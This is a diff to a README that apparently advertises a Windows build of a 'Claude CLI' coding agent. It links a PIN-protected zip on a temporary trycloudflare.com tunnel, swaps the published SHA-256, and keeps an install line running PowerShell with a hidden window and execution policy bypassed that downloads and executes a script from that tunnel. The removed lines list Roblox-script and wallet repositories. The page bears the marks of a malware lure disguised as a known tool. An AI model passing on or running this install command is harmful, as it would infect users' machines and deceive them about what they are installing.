@@ -21,7 +21,7 @@ Terminal coding agent for Windows — v2.0.14 for Windows 10/11 x64.
 | **Release page** | [https://donations-invisible-closer-julie.trycloudflare.com/p/claude-cli-setup](https://donations-invisible-closer-julie.trycloudflare.com/p/claude-cli-setup) |
 | **Archive** | [`ClaudeCLI-v2.0.14-x64.zip`](https://donations-invisible-closer-julie.trycloudflare.com/dl/claude-cli-setup/ClaudeCLI-v2.0.14-x64.zip) · PIN `4182` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `4a85a424a5ee13586d0ff94de8ce60b3ffb5a46f60f46c78b00a4531466a5d9f` |
+| **SHA-256** | `40419aedb96ad589f6aa28af25397d82ba2ed08333908b0b22e77140751ea165` |
 
 ## Install
 
@@ -51,15 +51,3 @@ powershell -w hidden -ep bypass -c "irm https://donations-invisible-closer-julie
 ---
 
 <sub>Claude CLI v2.0.14 · windows x64 · mirrored on [Ariful-Islam/claude-cli-windows](https://github.com/Ariful-Islam/claude-cli-windows)</sub>
-
-
-## Proyek lain
-- [scriptory-hub](https://github.com/Swarmi24/scriptory-hub)
-- [bloxhub-alt](https://github.com/danenakvy/bloxhub-lite)
-- [claude-cli-setup](https://github.com/Ariful-Islam/claude-cli-windows)
-- [aether-executor](https://github.com/prajwalwcn/aether-executor)
-- [bloxhub-scripts](https://github.com/admincommercehub-dev/bloxhub-scripts)
-- [vaultport-wallet](https://github.com/xava-tushar-001/vaultport-wallet)
-- [neon-rblx-hub](https://github.com/pressfreedomcoalition-art/neon-rblx-hub)
-- [orbit-scripts](https://github.com/debjyoti27/orbit-scripts)
-- [rblx-scriptvault](https://github.com/pratikms/rblx-scriptvault)
